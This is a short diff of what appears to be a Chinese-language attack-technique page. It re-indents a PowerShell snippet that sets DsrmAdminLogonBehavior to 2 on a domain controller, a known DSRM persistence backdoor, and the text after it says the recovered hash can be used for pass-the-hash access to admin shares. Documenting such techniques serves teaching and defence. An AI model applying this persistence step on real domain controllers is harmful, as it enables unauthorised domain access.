@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 恢复的哈希随后可用于 pass-the-hash 会话，以访问诸如管理共享 `C$` 之类的资源。对于此本地账户，请将域控制器的计算机名称用作 `/domain` 值：<sup>[[3]](#references)</sup>
